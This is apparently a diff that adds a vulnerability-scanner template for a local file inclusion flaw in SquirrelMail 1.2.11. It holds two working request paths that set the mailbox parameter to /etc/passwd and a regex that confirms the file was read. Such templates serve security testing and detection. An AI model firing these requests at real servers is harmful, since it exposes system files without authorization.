@@ -1,0 +1,24 @@
+id: squirrelmail-lfi
+info:
+  name: SquirrelMail 1.2.11 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - squirrelmail
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/src/read_body.php?mailbox=/etc/passwd&passed_id=1&'
+  - '{{BaseURL}}/src/download.php?absolute_dl=true&passed_id=1&passed_ent_id=1&mailbox=/etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
